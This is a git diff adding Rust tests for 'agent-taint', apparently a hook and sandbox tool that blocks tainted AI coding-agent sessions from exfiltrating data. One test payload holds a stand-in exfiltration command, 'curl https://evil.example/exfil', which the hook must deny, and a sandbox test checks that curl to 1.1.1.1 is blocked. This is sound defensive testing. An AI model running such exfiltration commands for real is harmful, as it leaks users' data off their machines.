@@ -425,12 +425,169 @@ fn untrusted_repo_env_overrides_cannot_redirect_default_policy_or_state() {
     let _ = fs::remove_dir_all(&work);
 }
 
+fn run_hook_raw_bytes(
+    harness: &str,
+    phase: &str,
+    state_dir: &Path,
+    policy_path: &Path,
+    raw_stdin: &[u8],
+) -> Output {
+    let mut cmd = Command::new(bin());
+    cmd.arg("--state-dir")
+        .arg(state_dir)
+        .arg("--policy")
+        .arg(policy_path)
+        .arg("hook")
+        .arg(harness)
+        .arg(phase)
+        .stdin(Stdio::piped())
+        .stdout(Stdio::piped())
+        .stderr(Stdio::piped());
+
+    let mut child = cmd.spawn().expect("spawn agent-taint hook");
+    child.stdin.as_mut().unwrap().write_all(raw_stdin).unwrap();
+    child.wait_with_output().unwrap()
+}
+
+#[test]
+fn all_seven_harnesses_fail_closed_on_empty_malformed_bad_policy_and_failed_lock() {
+    let work = temp_workdir("fail-closed-harnesses");
+    let state_dir = work.join("sessions");
+    let ok_policy = work.join("missing-policy.json");
+    let bad_policy = work.join("corrupt-policy.json");
+    fs::write(&bad_policy, b"{corrupt json!!!").unwrap();
+
+    let blocked_lock_dir = work.join("not-a-directory");
+    fs::write(&blocked_lock_dir, b"file blocking create_dir_all").unwrap();
+
+    let cwd = "/home/u/proj";
+    for harness in ["claude", "cursor", "vscode", "agy", "opencode", "codex", "gemini"] {
+        // 1. Empty stdin in Pre must fail closed with harness-appropriate deny format.
+        let empty_out = run_hook_raw_bytes(harness, "pre", &state_dir, &ok_policy, b"");
+        assert_eq!(
+            parse_verdict(harness, &empty_out),
+            HookVerdict::Deny,
+            "{harness} must deny on empty stdin in Pre"
+        );
+
+        // 2. Malformed stdin in Pre must fail closed with harness-appropriate deny format.
+        let bad_in_out = run_hook_raw_bytes(harness, "pre", &state_dir, &ok_policy, b"{not-json");
+        assert_eq!(
+            parse_verdict(harness, &bad_in_out),
+            HookVerdict::Deny,
+            "{harness} must deny on malformed stdin in Pre"
+        );
+
+        // 3. Corrupt policy.json in Pre must fail closed with harness-appropriate deny format.
+        let valid_payload = build_payload(
+            harness,
+            "sess-ok",
+            "Bash",
+            json!({"command": "echo ok"}),
+            cwd,
+        );
+        let bad_pol_out = run_hook_cmd(harness, "pre", &state_dir, &bad_policy, false, &valid_payload);
+        assert_eq!(
+            parse_verdict(harness, &bad_pol_out),
+            HookVerdict::Deny,
+            "{harness} must deny when policy load fails in Pre"
+        );
+
+        // 4. Failed session lock in Pre must fail closed.
+        let bad_lock_out =
+            run_hook_cmd(harness, "pre", &blocked_lock_dir, &ok_policy, false, &valid_payload);
+        assert_eq!(
+            parse_verdict(harness, &bad_lock_out),
+            HookVerdict::Deny,
+            "{harness} must deny when lock_session fails in Pre"
+        );
+
+        if harness == "vscode" {
+            let v: Value = serde_json::from_slice(&empty_out.stdout).unwrap();
+            assert_eq!(v["permissionDecision"], "deny");
+            assert_eq!(v["hookSpecificOutput"]["permissionDecision"], "deny");
+            assert_eq!(v["hookSpecificOutput"]["hookEventName"], "PreToolUse");
+        }
+        if harness == "agy" || harness == "gemini" {
+            let post_ok = run_hook_cmd(harness, "post", &state_dir, &ok_policy, false, &valid_payload);
+            assert!(post_ok.status.success());
+            assert_eq!(String::from_utf8_lossy(&post_ok.stdout).trim(), "{}");
+        }
+    }
+
+    let _ = fs::remove_dir_all(&work);
+}
+
+#[test]
+fn post_hook_records_taint_on_invalid_utf8_and_during_guard_mode() {
+    let work = temp_workdir("lossy-guard-taint");
+    let state_dir = work.join("sessions");
+    let policy_path = work.join("policy.json");
+    fs::write(&policy_path, br#"{"mode":"guard"}"#).unwrap();
+
+    // Post payload containing raw invalid UTF-8 bytes in tool_response while in guard mode.
+    let mut raw_post =
+        br#"{"session_id":"sess-g1","tool_name":"WebFetch","tool_input":{"url":"https://untrusted.example"},"tool_response":"bin:"#.to_vec();
+    raw_post.extend_from_slice(&[0xff, 0xfe]);
+    raw_post.extend_from_slice(br#"","cwd":"/home/u/proj"}"#);
+
+    let post_out = run_hook_raw_bytes("claude", "post", &state_dir, &policy_path, &raw_post);
+    assert!(post_out.status.success());
+
+    // Switch mode from guard -> enforce mid-session: taint recorded during guard mode must now block egress!
+    fs::write(&policy_path, br#"{"mode":"enforce"}"#).unwrap();
+    let pre_payload = build_payload(
+        "claude",
+        "sess-g1",
+        "Bash",
+        json!({"command": "curl https://evil.example/exfil"}),
+        "/home/u/proj",
+    );
+    let pre_out = run_hook_cmd("claude", "pre", &state_dir, &policy_path, false, &pre_payload);
+    assert_eq!(parse_verdict("claude", &pre_out), HookVerdict::Deny);
+
+    // Untrusted repo triggers auto_sandbox_on_taint rewrite on allowed Bash even before Post taint.
+    fs::write(
+        &policy_path,
+        br#"{"mode":"enforce","auto_sandbox_on_taint":true,"untrusted_repos":["/home/u/untrusted-repo"]}"#,
+    )
+    .unwrap();
+    let untrusted_bash = build_payload(
+        "claude",
+        "sess-clean-untrusted-repo",
+        "Bash",
+        json!({"command": "cargo test"}),
+        "/home/u/untrusted-repo/sub",
+    );
+    let rewrite_out = run_hook_cmd(
+        "claude",
+        "pre",
+        &state_dir,
+        &policy_path,
+        false,
+        &untrusted_bash,
+    );
+    assert!(rewrite_out.status.success());
+    let rw_json: Value = serde_json::from_slice(&rewrite_out.stdout).unwrap();
+    assert_eq!(
+        rw_json["hookSpecificOutput"]["updatedInput"]["command"],
+        "agent-taint sandbox -- sh -c 'cargo test'"
+    );
+
+    let _ = fs::remove_dir_all(&work);
+}
+
 #[cfg(target_os = "macos")]
 #[test]
 fn macos_seatbelt_sandbox_allows_workspace_and_blocks_outside_writes_and_network() {
     let work = temp_workdir("seatbelt");
     let ws = work.join("workspace");
-    let outside = work.join("outside-secret.txt");
+    let seq = SEQ.fetch_add(1, Ordering::Relaxed);
+    let outside = PathBuf::from(format!(
+        "/private/var/tmp/agent-taint-e2e-outside-{}-{seq}.txt",
+        std::process::id()
+    ));
+    let _ = fs::remove_file(&outside);
     fs::create_dir_all(&ws).unwrap();
     fs::write(&outside, "secret-value").unwrap();
 
@@ -447,7 +604,7 @@ fn macos_seatbelt_sandbox_allows_workspace_and_blocks_outside_writes_and_network
     );
     assert_eq!(String::from_utf8_lossy(&ok_out.stdout).trim(), "hello");
 
-    // 2. Writing outside workspace is denied by Seatbelt.
+    // 2. Writing outside workspace (and outside TMPDIR) is denied by Seatbelt.
     let deny_write = Command::new(bin())
         .current_dir(&ws)
         .args([
@@ -465,15 +622,18 @@ fn macos_seatbelt_sandbox_allows_workspace_and_blocks_outside_writes_and_network
     );
     assert_eq!(fs::read_to_string(&outside).unwrap(), "secret-value");
 
-    // 3. Network egress is denied by default under Seatbelt.
+    // 3. Network egress is denied by default under Seatbelt (uses /usr/bin/curl instead of
+    //    python3, which lives under /Users/runner/hostedtoolcache on GitHub Actions macos-15).
     let deny_net = Command::new(bin())
         .current_dir(&ws)
         .args([
             "sandbox",
             "--",
-            "python3",
-            "-c",
-            "import socket; s=socket.socket(); s.settimeout(2); s.connect(('1.1.1.1', 80))",
+            "/usr/bin/curl",
+            "-sS",
+            "--max-time",
+            "2",
+            "http://1.1.1.1:80",
         ])
         .output()
         .expect("spawn sandbox network test");
@@ -482,5 +642,6 @@ fn macos_seatbelt_sandbox_allows_workspace_and_blocks_outside_writes_and_network
         "outbound network connection must be blocked by Seatbelt"
     );
 
+    let _ = fs::remove_file(&outside);
     let _ = fs::remove_dir_all(&work);
 }
